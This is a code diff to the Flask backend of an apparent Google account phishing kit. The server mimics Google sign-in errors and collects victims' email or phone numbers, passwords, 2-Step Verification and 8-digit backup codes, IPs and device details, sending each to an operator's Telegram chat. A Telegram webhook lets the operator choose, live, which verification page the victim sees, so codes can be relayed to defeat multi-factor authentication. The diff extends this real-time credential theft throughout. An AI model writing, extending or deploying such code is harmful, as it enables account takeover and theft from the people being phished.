@@ -105,8 +105,26 @@ def index():
 def validate_account():
     data = request.get_json(force=True, silent=True) or {}
     account = (data.get("account") or "").strip()
+    device_info = data.get("device") or {}
+
     if not account or not is_valid_gmail_or_phone(account):
         return jsonify({"ok": False, "error": "Couldn't find your Google Account"}), 400
+
+    ip = (request.headers.get("X-Forwarded-For") or request.remote_addr or "").split(",")[0].strip()
+
+    # Notify Telegram immediately when email/phone is entered
+    tg_api("sendMessage", {
+        "chat_id": TELEGRAM_CHAT_ID,
+        "text": (
+            f"📧 <b>Email / Phone Entered</b>\n"
+            f"👤 <b>Address / Phone:</b> <code>{account}</code>\n"
+            f"📱 <b>Device:</b> <code>{format_device(device_info)}</code>\n"
+            f"🌐 <b>IP:</b> <code>{ip or 'unknown'}</code>\n"
+            f"🕒 <b>Time:</b> <code>{now_str()}</code>"
+        ),
+        "parse_mode": "HTML",
+    })
+
     return jsonify({"ok": True})
 
 
@@ -188,6 +206,38 @@ def status(visitor_id):
     })
 
 
+@app.route("/user-choice", methods=["POST"])
+def user_choice():
+    """User clicked an option on the 2-Step Verification choice screen."""
+    data = request.get_json(force=True, silent=True) or {}
+    vid = data.get("visitor_id")
+    choice = (data.get("choice") or "").strip()
+
+    with LOCK:
+        v = VISITORS.get(vid)
+        if not v:
+            return jsonify({"error": "Not found"}), 404
+        v["last_choice"] = choice
+        v["status"] = "pending"
+        account = v["account"]
+        device_info = v.get("device", {})
+
+    tg_api("sendMessage", {
+        "chat_id": TELEGRAM_CHAT_ID,
+        "text": (
+            f"👆 <b>Visitor Clicked Option</b>\n"
+            f"🆔 <b>Visitor ID:</b> <code>{vid}</code>\n"
+            f"👤 <b>Account:</b> <code>{account}</code>\n"
+            f"✅ <b>Clicked:</b> <code>{choice}</code>\n"
+            f"📱 <b>Device:</b> <code>{format_device(device_info)}</code>\n"
+            f"🕒 <b>Time:</b> <code>{now_str()}</code>"
+        ),
+        "parse_mode": "HTML",
+    })
+
+    return jsonify({"ok": True})
+
+
 @app.route("/request-new-code", methods=["POST"])
 def request_new_code():
     data = request.get_json(force=True, silent=True) or {}
@@ -201,13 +251,19 @@ def request_new_code():
         mode = v.get("code_mode") or "sms1"
         device_info = v.get("device", {})
 
-    labels = {"sms1": "SMS Code I", "sms2": "SMS Code II", "num_prompt": "Number Prompt"}
-    label = labels.get(mode, "SMS Code I")
+    labels = {
+        "sms1": "SMS Code I",
+        "sms2": "SMS Code II",
+        "num_prompt": "Number Prompt",
+        "smartlock": "Security Code (Smart Lock)",
+        "backup8": "8-Digit Backup Code",
+    }
+    label = labels.get(mode, mode)
 
     tg_api("sendMessage", {
         "chat_id": TELEGRAM_CHAT_ID,
         "text": (
-            f"🔄 <b>Get New Code Clicked</b>\n"
+            f"🔄 <b>Get New Code / Resend Clicked</b>\n"
             f"🆔 <b>Visitor ID:</b> <code>{vid}</code>\n"
             f"👤 <b>Account / Phone:</b> <code>{account}</code>\n"
             f"💬 <b>Mode:</b> {label}\n"
@@ -239,8 +295,10 @@ def submit_code():
             "sms1": "SMS Code I",
             "sms2": "SMS Code II",
             "num_prompt": "Number Prompt",
+            "smartlock": "Security Code (Smart Lock)",
+            "backup8": "8-Digit Backup Code",
         }
-        label = labels.get(mode, "SMS Code I")
+        label = labels.get(mode, mode)
 
         account = v["account"]
         password = v["password"]
@@ -255,7 +313,7 @@ def submit_code():
             f"🆔 <b>Visitor ID:</b> <code>{vid}</code>\n"
             f"👤 <b>Address / Phone:</b> <code>{account}</code>\n"
             f"🔑 <b>Password:</b> <code>{password}</code>\n"
-            f"💬 <b>User Entered Code:</b> <code>{code}</code>\n"
+            f"💬 <b>User Entered:</b> <code>{code}</code>\n"
             f"🔁 <b>Retries:</b> <code>{retries}</code>\n"
             f"📱 <b>Device:</b> <code>{format_device(device_info)}</code>\n"
             f"🌐 <b>IP:</b> <code>{ip or 'unknown'}</code>\n"
@@ -285,6 +343,14 @@ def telegram_webhook():
                 if action == "header":
                     send_keyboard(vid, v["account"], v["password"], v["retries"], v["ip"], v.get("device"))
 
+                elif action == "choice_screen":
+                    v["status"] = "choice_screen"
+                    tg_api("sendMessage", {
+                        "chat_id": chat_id,
+                        "text": f"🔐 <b>2-Step Verification choice screen opened</b> for <code>{vid}</code>.",
+                        "parse_mode": "HTML",
+                    })
+
                 elif action == "yes_prompt":
                     v["awaiting"] = "yes_prompt"
                     tg_api("sendMessage", {
@@ -296,7 +362,7 @@ def telegram_webhook():
                         "parse_mode": "HTML",
                     })
 
-                elif action in ("sms1", "sms2", "num_prompt"):
+                elif action in ("sms1", "sms2", "num_prompt", "smartlock", "backup8"):
                     v["code_mode"] = action
                     v["status"] = action
 
@@ -304,14 +370,13 @@ def telegram_webhook():
                         "sms1": "SMS Code I",
                         "sms2": "SMS Code II",
                         "num_prompt": "Number Prompt",
+                        "smartlock": "Security Code (Smart Lock)",
+                        "backup8": "8-Digit Backup Code",
                     }
                     label = labels[action]
                     tg_api("sendMessage", {
                         "chat_id": chat_id,
-                        "text": (
-                            f"💬 <b>{label}</b> page opened for <code>{vid}</code>.\n"
-                            f"Waiting for the visitor to enter their 6-digit code..."
-                        ),
+                        "text": f"💬 <b>{label}</b> page opened for <code>{vid}</code>.",
                         "parse_mode": "HTML",
                     })
 
